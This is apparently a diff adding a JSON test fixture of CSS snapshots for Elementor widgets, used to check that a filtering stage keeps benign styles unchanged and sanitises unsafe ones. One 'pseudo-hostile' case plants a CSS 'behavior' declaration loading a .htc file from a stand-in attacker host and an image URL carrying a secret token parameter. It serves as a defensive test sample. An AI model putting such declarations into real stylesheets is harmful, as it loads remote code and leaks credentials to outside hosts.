@@ -1,0 +1,230 @@
+{
+  "note": "Phase 4 A2 baseline gap CSS snapshot over the fabricated harness corpus, captured from mapper output before Group D filtering. Benign blocks must stay byte-identical through translation; the pseudo-hostile and media-scoped-authored blocks are the deliberate diffs Group D makes (unsafe declarations dropped, token query parameter stripped, unjustified importance removed; media-scoped authored value wrapped in its media query instead of emitted bare).",
+  "cases": [
+    {
+      "name": "gradient-text",
+      "widgetKey": "heading",
+      "gaps": [
+        {
+          "name": "Gradient text",
+          "css": "selector .elementor-heading-title {\n  background-image: linear-gradient(90deg, rgb(37, 99, 235), rgb(16, 185, 129));\n  -webkit-background-clip: text;\n  background-clip: text;\n  -webkit-text-fill-color: transparent;\n  color: transparent;\n}",
+          "kind": "gradient-text"
+        }
+      ]
+    },
+    {
+      "name": "multi-layer-shadow",
+      "widgetKey": "container",
+      "gaps": [
+        {
+          "name": "Multiple box-shadow layers",
+          "css": "selector {\n  box-shadow: 0 1px 2px rgba(0, 0, 0, 0.1), 0 12px 32px rgba(15, 23, 42, 0.18);\n}",
+          "kind": "multi-layer-shadow"
+        }
+      ]
+    },
+    {
+      "name": "multi-layer-text-shadow",
+      "widgetKey": "heading",
+      "gaps": [
+        {
+          "name": "Multiple text-shadow layers",
+          "css": "selector .elementor-heading-title {\n  text-shadow: 0 1px 0 rgb(255, 255, 255), 0 8px 24px rgba(15, 23, 42, 0.35);\n}",
+          "kind": "multi-layer-shadow"
+        }
+      ]
+    },
+    {
+      "name": "elliptical-radius",
+      "widgetKey": "container",
+      "gaps": [
+        {
+          "name": "Elliptical border radius",
+          "css": "selector {\n  border-radius: 40px 40px 8px 8px / 24px 24px 8px 8px;\n}",
+          "kind": "elliptical-radius"
+        }
+      ]
+    },
+    {
+      "name": "backdrop-filter",
+      "widgetKey": "container",
+      "gaps": [
+        {
+          "name": "Backdrop filter",
+          "css": "selector {\n  backdrop-filter: blur(12px);\n  -webkit-backdrop-filter: blur(12px);\n}",
+          "kind": "backdrop-filter"
+        }
+      ]
+    },
+    {
+      "name": "clip-path",
+      "widgetKey": "image",
+      "gaps": [
+        {
+          "name": "Clip-path shape",
+          "css": "selector .elementor-image img {\n  clip-path: polygon(0 0, 100% 0, 100% 88%, 0 100%);\n}",
+          "kind": "clip-path"
+        }
+      ]
+    },
+    {
+      "name": "pseudo-benign",
+      "widgetKey": "heading",
+      "gaps": [
+        {
+          "name": "Pseudo-element decoration (::before)",
+          "css": "selector .elementor-heading-title::before {\n  content: \"\";\n  display: block;\n  width: 48px;\n  height: 4px;\n  background-color: rgb(37, 99, 235);\n}",
+          "kind": "pseudo-decoration"
+        }
+      ]
+    },
+    {
+      "name": "pseudo-hostile",
+      "widgetKey": "heading",
+      "gaps": [
+        {
+          "name": "Pseudo-element decoration (::after)",
+          "css": "selector .elementor-heading-title::after {\n  content: \"\";\n  display: block;\n  width: 24px;\n  behavior: url(https://evil.example.invalid/x.htc);\n  background-image: url(\"https://cdn.example.invalid/dot.png?token=SECRETTOKEN&v=2\");\n  color: rgb(220, 38, 38);\n}",
+          "kind": "pseudo-decoration"
+        }
+      ]
+    },
+    {
+      "name": "clamp-font-size",
+      "widgetKey": "heading",
+      "gaps": [
+        {
+          "name": "clamp() fluid font size",
+          "css": "selector .elementor-heading-title {\n  font-size: clamp(28px, 4vw, 56px);\n}",
+          "kind": "clamp-typography"
+        }
+      ]
+    },
+    {
+      "name": "clamp-letter-spacing",
+      "widgetKey": "heading",
+      "gaps": [
+        {
+          "name": "clamp() letter spacing",
+          "css": "selector .elementor-heading-title {\n  letter-spacing: clamp(0.5px, 0.2vw, 2px);\n}",
+          "kind": "clamp-typography"
+        }
+      ]
+    },
+    {
+      "name": "hover-focus-state",
+      "widgetKey": "button",
+      "gaps": [
+        {
+          "name": "Hover state styling",
+          "css": "selector .elementor-button {\n  transition: transform, box-shadow 0.2s ease;\n}\nselector .elementor-button:hover {\n  transform: translateY(-2px);\n  box-shadow: 0 10px 24px rgba(37, 99, 235, 0.35);\n}",
+          "kind": "hover-focus-state"
+        },
+        {
+          "name": "Focus state styling",
+          "css": "selector .elementor-button:focus {\n  outline: 3px solid rgb(147, 197, 253);\n}",
+          "kind": "hover-focus-state"
+        }
+      ]
+    },
+    {
+      "name": "transform",
+      "widgetKey": "container",
+      "gaps": [
+        {
+          "name": "Transform",
+          "css": "selector {\n  transform: rotate(-2deg);\n}",
+          "kind": "other"
+        }
+      ]
+    },
+    {
+      "name": "compound-filter",
+      "widgetKey": "image",
+      "gaps": [
+        {
+          "name": "Compound CSS filter",
+          "css": "selector .elementor-image img {\n  filter: saturate(1.2) contrast(1.05);\n}",
+          "kind": "other"
+        }
+      ]
+    },
+    {
+      "name": "relative-offset",
+      "widgetKey": "container",
+      "gaps": [
+        {
+          "name": "Relative position offset",
+          "css": "selector {\n  position: relative;\n  top: -12px;\n}",
+          "kind": "other"
+        }
+      ]
+    },
+    {
+      "name": "overflow",
+      "widgetKey": "heading",
+      "gaps": [
+        {
+          "name": "Overflow",
+          "css": "selector {\n  overflow: hidden;\n}",
+          "kind": "other"
+        }
+      ]
+    },
+    {
+      "name": "gradient-form-submit",
+      "widgetKey": "form",
+      "gaps": [
+        {
+          "name": "Gradient submit button",
+          "css": "selector .elementor-button {\n  background: linear-gradient(90deg, rgb(37, 99, 235), rgb(16, 185, 129));\n}",
+          "kind": "gradient-background"
+        }
+      ]
+    },
+    {
+      "name": "responsive-css-null",
+      "widgetKey": "heading",
+      "gaps": [
+        {
+          "name": "Responsive overflow_x on Mobile",
+          "css": null,
+          "kind": "responsive-property"
+        }
+      ]
+    },
+    {
+      "name": "media-scoped-authored",
+      "widgetKey": "heading",
+      "gaps": [
+        {
+          "name": "clamp() fluid font size",
+          "css": "selector .elementor-heading-title {\n  font-size: clamp(20px, 6vw, 30px);\n}",
+          "kind": "clamp-typography"
+        }
+      ]
+    },
+    {
+      "name": "conflict-indeterminable",
+      "widgetKey": "heading",
+      "gaps": [
+        {
+          "name": "Backdrop filter",
+          "css": "selector {\n  backdrop-filter: blur(16px);\n  -webkit-backdrop-filter: blur(16px);\n}",
+          "kind": "backdrop-filter"
+        }
+      ]
+    },
+    {
+      "name": "inline-authored",
+      "widgetKey": "heading",
+      "gaps": [
+        {
+          "name": "clamp() fluid font size",
+          "css": "selector .elementor-heading-title {\n  font-size: clamp(24px, 3vw, 44px);\n}",
+          "kind": "clamp-typography"
+        }
+      ]
+    }
+  ]
+}
